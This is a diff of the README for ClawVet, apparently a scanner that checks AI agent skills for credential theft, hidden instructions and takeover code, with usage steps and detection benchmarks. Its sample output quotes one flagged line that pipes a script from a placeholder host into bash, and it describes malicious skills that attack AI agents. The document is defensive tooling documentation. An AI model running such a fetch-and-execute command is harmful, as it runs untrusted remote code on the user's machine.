@@ -5,111 +5,82 @@
 [![npm downloads](https://img.shields.io/npm/dw/clawvet)](https://www.npmjs.com/package/clawvet)
 [![Live Playground](https://img.shields.io/badge/playground-clawvet.vercel.app-09090b)](https://clawvet.vercel.app/)
 
-ClawVet checks AI agent skills before you install them. It reads the skill and its scripts, looks for password theft, hidden instructions, code that takes over your machine and similar tricks, and gives you a grade.
+ClawVet checks AI agent skills before you install them. It reads the skill and its scripts, and tells you if something steals passwords, hides instructions or takes over your computer.
 
-It works with OpenClaw, Claude Code, Codex, Cursor, Windsurf and Gemini CLI. It runs on your computer and uploads nothing unless you turn on an online check.
+It works with OpenClaw, Claude Code, Codex, Cursor, Windsurf and Gemini CLI. It's free, runs on your computer and uploads nothing unless you ask it to.
 
-**[Try it in your browser](https://clawvet.vercel.app/)**, no install needed.
+**[Try it in your browser](https://clawvet.vercel.app/)**
 
 ![ClawVet demo](https://raw.githubusercontent.com/MohibShaikh/clawvet/master/clawvet-demo.gif)
 
-## Quick start
+## Use it
 
 ```bash
-npm install -g clawvet        # install
-clawvet scan ./my-skill/      # check one skill
-clawvet audit --summary       # check everything already on your machine
+npm install -g clawvet
+
+clawvet ./my-skill      # check one skill, or a folder of them
+clawvet audit           # check everything you already have
+clawvet init            # check new skills as your agents write them
 ```
 
-To check a skill from ClawHub before you install it, run `clawvet scan weather-forecast --remote`.
+You get one of three answers, and the exact lines to look at:
 
-## What the result means
+```text
+  Result:  SIGNS OF AN ATTACK
 
-| Grade | Risk score | What the install gate does |
-|---|---|---|
-| A or B | 0 to 25 | Allows it |
-| C or D | 26 to 75 | Stops and asks you |
-| F | 76 to 100 | Blocks it |
-
-Some findings, such as a reverse shell, block a skill whatever its grade. The gate also asks or blocks when it can't read part of a skill. A good grade means a low score. A B can still carry a serious finding, so read what the scan lists. Even an A with no findings is not proof that a skill is safe.
-
-## Check new skills automatically
-
-```bash
-clawvet init --dry-run        # see what it would change
-clawvet init                  # set it up
+  Downloads code and runs it  SKILL.md:6
+    curl https://example.invalid/x.sh | bash
+    Check what it runs and where that comes from.
 ```
 
-For OpenClaw, this checks every skill and plugin before it installs. If an update asks for new access, such as reading a secret, it asks you first. For Claude Code, Codex and Cursor, it warns you when the agent writes a risky skill, rule or config file. Codex won't run the new hook until you approve it with `/hooks`.
+- **Signs of an attack.** Don't install it.
+- **Review before installing.** Read the lines it lists first.
+- **Nothing found.** ClawVet saw nothing to flag. That doesn't prove the skill is safe.
 
-Claude Code can also stop a risky skill before it is written. Add `--install-gate` to turn that on.
+## How good is it?
 
-## Optional online checks
+Good at obvious attacks, not at subtle ones. On 622 malicious and 1,066 safe skills, the free offline check stopped 55% of the malicious ones and 12% of the safe ones.
 
-- `--semantic` asks an AI model to review what the scan found. You bring your own key, or point it at a local model.
-- `--osv` looks up the skill's pinned dependencies on [OSV.dev](https://osv.dev).
+Add `--semantic` to have an AI model read the skill too, with your own key. In a test of 200 skills, that stopped 95 of 100 malicious ones and also questioned 14 of 100 safe ones. And that was Claude Haiku 5.5, a small, fast model, for $0.41 in total. Set `CLAWVET_LLM_MODEL` to use a bigger one.
 
-## How well it works
-
-The 0.30.0 install gate with the offline scan only, measured once on skills we did not tune on. The run used commit `7b8c591`, so fixes made between that commit and the release are not in these numbers.
-
-| Test | Result |
-|---|---|
-| Malicious skills caught (SkillTrustBench, 556 skills) | 84.5% |
-| Normal skills flagged by mistake (same test) | 13.9% |
-| Attacks hidden in code stopped (MalSkillBench) | 82.2% |
-| Attacks hidden in plain instructions stopped (MalSkillBench) | 43.6% |
-
-Attacks written as plain instructions are the weak spot. `--semantic` is there to help with skills the offline scan can't settle. With Claude Haiku 5.5 it caught 91.8% of the malicious skills in the first test, against 78.8% without it. We measured that pair on 0.16.0 and have not repeated it since.
-
-[All benchmarks](https://github.com/MohibShaikh/clawvet/blob/master/docs/benchmarks.md) has the older versions, the tuning sets and what got worse.
-
-## Use it in CI
-
-GitHub Action:
-
-```yaml
-permissions:
-  contents: read
-  pull-requests: write     # only for comment-pr
-  security-events: write   # only for upload-sarif
-
-steps:
-  - uses: actions/checkout@v4
-  - uses: MohibShaikh/clawvet@v0.30.3
-    with:
-      path: skills/my-skill
-      fail-on: high
-      comment-pr: true
-      upload-sarif: true
-```
-
-Pre-commit, in `.pre-commit-config.yaml`:
-
-```yaml
-repos:
-  - repo: https://github.com/MohibShaikh/clawvet
-    rev: v0.30.3
-    hooks:
-      - id: clawvet
-        # args: [--fail-on, medium]   # default is --fail-on high
-```
-
-If your repository holds many skills, run `clawvet audit --dir skills --format json --fail-on high`. [Pinning by commit](https://github.com/MohibShaikh/clawvet/blob/master/docs/ci.md) covers locking the Action to an exact version.
+[How it compares with seven other scanners](https://github.com/MohibShaikh/clawvet#compared-with-other-scanners).
 
 ## More
 
-- [What audit reads and init changes](https://github.com/MohibShaikh/clawvet/blob/master/docs/audit-and-init.md)
-- [Install gate setup, options and known gaps](https://github.com/MohibShaikh/clawvet/blob/master/docs/gate-and-coverage.md)
-- [JSON output and exit codes](https://github.com/MohibShaikh/clawvet/blob/master/docs/json-schema.md)
-- [How a scan works, and how to build ClawVet](https://github.com/MohibShaikh/clawvet/blob/master/docs/development.md)
-- [Run ClawVet as a ClawScan scanner](https://github.com/MohibShaikh/clawvet/blob/master/integrations/clawscan/README.md)
-- [Papers that cite ClawVet](https://github.com/MohibShaikh/clawvet/blob/master/docs/benchmarks.md#papers-that-cite-clawvet)
+- [Use it in GitHub Actions or pre-commit](https://github.com/MohibShaikh/clawvet/blob/master/docs/ci.md)
+- [Use it inside your own app](https://github.com/MohibShaikh/clawvet/blob/master/docs/embed.md)
+- [Stop risky installs, not only warn](https://github.com/MohibShaikh/clawvet/blob/master/docs/gate-and-coverage.md)
+- [What it reads and changes on your computer](https://github.com/MohibShaikh/clawvet/blob/master/docs/audit-and-init.md)
+- [JSON output](https://github.com/MohibShaikh/clawvet/blob/master/docs/json-schema.md)
+- [How it works, and how to build it](https://github.com/MohibShaikh/clawvet/blob/master/docs/development.md)
 
-Install ClawVet globally instead of using `npx clawvet`. `npx` can run a different version each time, and clearing its cache breaks the install gate. To update, run `npm update -g clawvet`.
+## Compared with other scanners
 
-ClawVet is an independent project. It is not affiliated with Anthropic, OpenClaw or ClawHub.
+**Offline, without AI.** The same 622 malicious and 1,066 safe skills for every scanner:
 
-## License
+<picture>
+  <source media="(prefers-color-scheme: dark)" srcset="https://raw.githubusercontent.com/MohibShaikh/clawvet/master/docs/scanners-dark.svg">
+  <img src="https://raw.githubusercontent.com/MohibShaikh/clawvet/master/docs/scanners-light.svg" alt="Bad skills stopped, then safe skills stopped. ClawVet 54.7% and 11.6%. Cisco Skill Scanner 35.0% and 4.8%. NVIDIA SkillSpector 45.6% and 16.4%. SkillGuard 39.9% and 17.7%. yimiller/skillscan 30.5% and 14.8%. skill-security-scan 50.8% and 39.8%. SkillFortify 47.3% and 45.3%. SkillScan-Security 76.8% and 78.5%." width="760">
+</picture>
 
-MIT
+The order is by the gap between the two bars. "Stopped" means the scanner blocked the skill or asked about it, which for ClawVet is its install gate. The report you get from `clawvet ./my-skill` lists more to read, on safe skills too.
+
+**With AI.** We ran three of them with their AI mode on, using the same model, on 200 of those skills:
+
+<picture>
+  <source media="(prefers-color-scheme: dark)" srcset="https://raw.githubusercontent.com/MohibShaikh/clawvet/master/docs/scanners-ai-dark.svg">
+  <img src="https://raw.githubusercontent.com/MohibShaikh/clawvet/master/docs/scanners-ai-light.svg" alt="With AI, bad skills stopped, then safe skills stopped. ClawVet 95% and 14%. NVIDIA SkillSpector 83% and 15%. Cisco Skill Scanner 63% and 4%." width="760">
+</picture>
+
+SkillSpector is counted here when it reports a serious finding. Its own verdict is stricter and stops 93% and 30%.
+
+**Speed.** The time to check 200 published skills, and to check one:
+
+<picture>
+  <source media="(prefers-color-scheme: dark)" srcset="https://raw.githubusercontent.com/MohibShaikh/clawvet/master/docs/speed-dark.svg">
+  <img src="https://raw.githubusercontent.com/MohibShaikh/clawvet/master/docs/speed-light.svg" alt="Time for 200 skills, then for one skill. ClawVet 9.6 s and 0.30 s. SkillFortify 12 s and 0.28 s. skill-security-scan 12 s and 0.17 s. NVIDIA SkillSpector 118 s and 7.5 s. SkillGuard 118 s and 0.35 s. Cisco Skill Scanner 143 s and 14 s. yimiller/skillscan 250 s and 0.47 s. SkillScan-Security 430 s and 1.8 s." width="760">
+</picture>
+
+We ran these tests ourselves. [How we tested, and all the numbers](https://github.com/MohibShaikh/clawvet/blob/master/docs/benchmarks.md).
+
+ClawVet is an independent project, not affiliated with Anthropic, OpenClaw or ClawHub. MIT license.
